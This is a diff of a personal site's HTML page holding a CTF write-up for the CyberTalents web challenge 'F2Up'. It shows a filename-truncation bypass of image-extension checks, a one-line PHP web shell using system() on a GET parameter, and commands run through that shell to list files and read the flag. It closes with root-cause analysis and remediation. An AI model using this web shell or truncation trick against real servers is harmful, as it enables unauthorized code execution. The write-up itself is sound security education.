@@ -4,14 +4,23 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Test a remote image-fetch workflow, inspect upload validation, and verify the challenge&#x27;s controlled server-side execution path.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="F2Up — CyberTalents / Web | humo8dy">
+  <meta property="og:description" content="Test a remote image-fetch workflow, inspect upload validation, and verify the challenge&#x27;s controlled server-side execution path.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/web/f2up/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/web/f2up/">
+  <title>F2Up — CyberTalents / Web | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-f2up">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +28,157 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Web">Web</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">F2Up</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / WEB</div>
+      <h1 id="kb-writeup-title">F2Up</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Test a remote image-fetch workflow, inspect upload validation, and verify the challenge&#x27;s controlled server-side execution path.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Web</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Medium</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/F2Up/F2Up.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/web/dapdap/">← Dapdap</a></span><span id="kb-next"><a href="/ctfs/cybertalents/web/game-zone/">Game Zone →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#f2up-cybertalents-write-up" data-target-id="f2up-cybertalents-write-up" data-level="2">F2Up — CyberTalents Write-up</a><a href="#1-challenge-overview" data-target-id="1-challenge-overview" data-level="2">1. Challenge Overview</a><a href="#2-initial-analysis" data-target-id="2-initial-analysis" data-level="2">2. Initial Analysis</a><a href="#3-vulnerability-analysis" data-target-id="3-vulnerability-analysis" data-level="2">3. Vulnerability Analysis</a><a href="#4-exploitation-steps" data-target-id="4-exploitation-steps" data-level="2">4. Exploitation Steps</a><div class="kb-toc-children"><a href="#step-1-create-the-payload" data-target-id="step-1-create-the-payload" data-level="3">Step 1 — Create the payload</a><a href="#step-2-host-the-file" data-target-id="step-2-host-the-file" data-level="3">Step 2 — Host the file</a><a href="#step-3-submit-the-url" data-target-id="step-3-submit-the-url" data-level="3">Step 3 — Submit the URL</a><a href="#step-4-verify-the-saved-file" data-target-id="step-4-verify-the-saved-file" data-level="3">Step 4 — Verify the saved file</a><a href="#step-5-confirm-command-execution" data-target-id="step-5-confirm-command-execution" data-level="3">Step 5 — Confirm command execution</a><a href="#step-6-locate-the-flag-file" data-target-id="step-6-locate-the-flag-file" data-level="3">Step 6 — Locate the flag file</a><a href="#step-7-read-the-flag" data-target-id="step-7-read-the-flag" data-level="3">Step 7 — Read the flag</a></div><a href="#5-final-result" data-target-id="5-final-result" data-level="2">5. Final Result</a><a href="#6-technical-analysis" data-target-id="6-technical-analysis" data-level="2">6. Technical Analysis</a><div class="kb-toc-children"><a href="#why-the-attack-worked" data-target-id="why-the-attack-worked" data-level="3">Why the attack worked</a><a href="#root-cause" data-target-id="root-cause" data-level="3">Root cause</a></div><a href="#7-remediation" data-target-id="7-remediation" data-level="2">7. Remediation</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="f2up-cybertalents-write-up">F2Up — CyberTalents Write-up</h2>
+<p><strong>Category:</strong> Web Security<br>
+<strong>Difficulty:</strong> Medium<br>
+<strong>Platform:</strong> CyberTalents</p>
+<hr>
+<h2 id="1-challenge-overview">1. Challenge Overview</h2>
+<p>The challenge provides a web application that accepts an image URL, downloads the remote file on the server, and displays it as a background inside a laptop mockup.</p>
+<p>My objective was to investigate the download and filename-validation logic, determine whether it could be bypassed, and retrieve the challenge flag in the authorized lab environment.</p>
+<blockquote>
+<p><strong>Note:</strong> The flag and the exact flag filename are intentionally redacted.</p>
+</blockquote>
+<h2 id="2-initial-analysis">2. Initial Analysis</h2>
+<p>The page contained:</p>
+<ul>
+<li>An input labeled <strong>“Type a valid image url”</strong>.</li>
+<li>Image-sizing options (<code>100%</code>, <code>Contain</code>, <code>Cover</code>, and <code>Unset</code>).</li>
+<li>A background-color picker.</li>
+<li>A laptop preview area.</li>
+</ul>
+<p>I submitted a normal image URL and observed that the application fetched the remote file and stored it under <code>/images/</code>.</p>
+<p>My observations were:</p>
+<ol>
+<li>The application expected a URL ending in an image extension such as <code>.gif</code>.</li>
+<li>The server-side download behavior was consistent with the use of <code>wget</code>.</li>
+<li>A URL ending directly in <code>.php</code> was rejected by the image-extension validation.</li>
+<li>The web root contained a file named <code>wget.php</code>, which provided another clue about the download implementation.</li>
+</ol>
+<h2 id="3-vulnerability-analysis">3. Vulnerability Analysis</h2>
+<p>The weakness was a mismatch between the filename checked by the application and the filename ultimately written by the downloader.</p>
+<p>The challenge behavior was consistent with a filename-truncation issue: a long remote filename could be accepted because its original suffix looked like an image extension, while the downloader's saved filename was shortened so that the resulting name ended in <code>.php</code>.</p>
+<p>For the tested challenge environment, the filename was constructed as:</p>
+<ul>
+<li>232 filler characters (<code>X</code>)</li>
+<li><code>.php</code></li>
+<li><code>.gif</code></li>
+</ul>
+<p>The complete remote filename is therefore <code>X</code> repeated 232 times followed by <code>.php.gif</code>. The intended truncation boundary leaves the <code>.php</code> portion in the saved filename and removes the trailing <code>.gif</code>.</p>
+<p><strong>Important:</strong> Filename-length behavior can vary with the downloader version, options, URL handling, and filesystem. The 236-character boundary is the behavior observed in this challenge environment; it should not be assumed to apply universally.</p>
+<h2 id="4-exploitation-steps">4. Exploitation Steps</h2>
+<h3 id="step-1-create-the-payload">Step 1 — Create the payload</h3>
+<p>I created a small PHP command-execution payload and gave the remote file a carefully constructed long name. The generator is provided separately:</p>
+<p><a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/F2Up/scripts/create_payload.sh" target="_blank" rel="noopener noreferrer"><code>scripts/create_payload.sh</code></a></p>
+<p>The payload source is:</p>
+<div class="language-php highlight">
+<span></span><code><span class="cp">&lt;?php</span> <span class="k">echo</span> <span class="nb">system</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s2">"cmd"</span><span class="p">]);</span> <span class="cp">?&gt;</span>
+</code></div>
+<p>This payload is intentionally included as a separate file under <code>payloads/</code>.</p>
+<h3 id="step-2-host-the-file">Step 2 — Host the file</h3>
+<p>I hosted the generated file at a location that provided a direct download URL, then copied its raw URL.</p>
+<p>The URL format was similar to:</p>
+<div class="language-text highlight">
+<span></span><code>https://raw.githubusercontent.com/&lt;user&gt;/&lt;repo&gt;/&lt;branch&gt;/&lt;path&gt;/&lt;long-filename&gt;.php.gif
+</code></div>
+<p>I replaced the placeholders with the values from my own repository. The URL had to preserve the full filename, including the final <code>.gif</code> suffix.</p>
+<h3 id="step-3-submit-the-url">Step 3 — Submit the URL</h3>
+<p>I pasted the raw URL into the challenge's image URL field and submitted it.</p>
+<p>The application downloaded the remote file. In the tested environment, the saved filename was shortened so that it ended in <code>.php</code>.</p>
+<h3 id="step-4-verify-the-saved-file">Step 4 — Verify the saved file</h3>
+<p>I checked the <code>/images/</code> location and identified the resulting PHP-named file.</p>
+<p></p><div class="language-text highlight">
+<span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php
+</code></div>
+<img width="804" height="247" alt="image" src="https://github.com/user-attachments/assets/ccd8d98d-692c-40c1-a26c-36bc53e8dc1e" loading="lazy" decoding="async"><p></p>
+<h3 id="step-5-confirm-command-execution">Step 5 — Confirm command execution</h3>
+<p>I requested the uploaded file with a harmless working-directory command:</p>
+<p></p><div class="language-text highlight">
+<span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php?cmd=pwd
+</code></div>
+<img width="804" height="247" alt="image" src="https://github.com/user-attachments/assets/8d54d828-0632-41e5-825d-fd9b54c86cab" loading="lazy" decoding="async"><p></p>
+<p>Observed output:</p>
+<div class="language-text highlight">
+<span></span><code>/var/www/html/images
+</code></div>
+<p>This confirmed that the server was interpreting the uploaded file as PHP and executing the supplied command.</p>
+<p>For convenience, <code>scripts/exploit.sh</code> accepts the shell URL and a command, URL-encodes the command, and sends the request.</p>
+<h3 id="step-6-locate-the-flag-file">Step 6 — Locate the flag file</h3>
+<p>I listed the web root:</p>
+<p></p><div class="language-text highlight">
+<span></span><code>?cmd=ls%20-la%20/var/www/html
+</code></div>
+<img width="1442" height="82" alt="image" src="https://github.com/user-attachments/assets/6a2f2b09-5cd0-4ab4-b42b-a208d7d3362e" loading="lazy" decoding="async"><p></p>
+<p>The output revealed a flag file. Its exact name is redacted in this public write-up:</p>
+<div class="language-text highlight">
+<span></span><code>FLAG_&lt;REDACTED&gt;.txt
+</code></div>
+<h3 id="step-7-read-the-flag">Step 7 — Read the flag</h3>
+<p>I read the discovered file from within the authorized challenge environment:</p>
+<div class="language-text highlight">
+<span></span><code>cat /var/www/html/FLAG_&lt;REDACTED&gt;.txt
+</code></div>
+<p>The response contained the challenge flag. <strong>The flag value is intentionally hidden.</strong></p>
+<h2 id="5-final-result">5. Final Result</h2>
+<div class="language-text highlight">
+<span></span><code>FLAG: REDACTED
+</code></div>
+<h2 id="6-technical-analysis">6. Technical Analysis</h2>
+<h3 id="why-the-attack-worked">Why the attack worked</h3>
+<ul>
+<li><strong>Extension-only validation:</strong> The application accepted the original URL because its filename ended in <code>.gif</code>.</li>
+<li><strong>Filename transformation:</strong> The downloader saved a shortened filename in the tested environment, changing the effective extension.</li>
+<li><strong>Executable upload directory:</strong> PHP execution was enabled for files stored under <code>/images/</code>.</li>
+<li><strong>Insufficient content validation:</strong> The application did not adequately verify that the downloaded content was actually an image.</li>
+</ul>
+<h3 id="root-cause">Root cause</h3>
+<p>The application trusted a user-controlled filename suffix before downloading the file, but did not verify the final saved filename or content after the downloader processed it. The mismatch allowed a file intended to be treated as an image to be saved with a PHP extension in an executable web directory.</p>
+<h2 id="7-remediation">7. Remediation</h2>
+<p>To prevent this class of issue:</p>
+<ol>
+<li>Generate a random server-side filename instead of trusting a remote filename.</li>
+<li>Validate the downloaded content using an image parser and appropriate MIME/content checks; do not rely only on the URL suffix.</li>
+<li>Avoid passing user-controlled URLs or filenames directly to shell commands.</li>
+<li>If a downloader is required, use a safe API and explicitly control the output filename.</li>
+<li>Enforce file-size, filename-length, redirect, and destination restrictions.</li>
+<li>Store uploaded files outside the web root where possible.</li>
+<li>Disable script execution in upload directories.</li>
+<li>Restrict outbound requests to reduce server-side request forgery (SSRF) risks.</li>
+</ol>
+<hr>
+<p><strong>Disclaimer:</strong> This write-up and its scripts are intended for the CyberTalents challenge or another environment where I have explicit authorization to test. Do not use the payload against systems without permission.</p></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
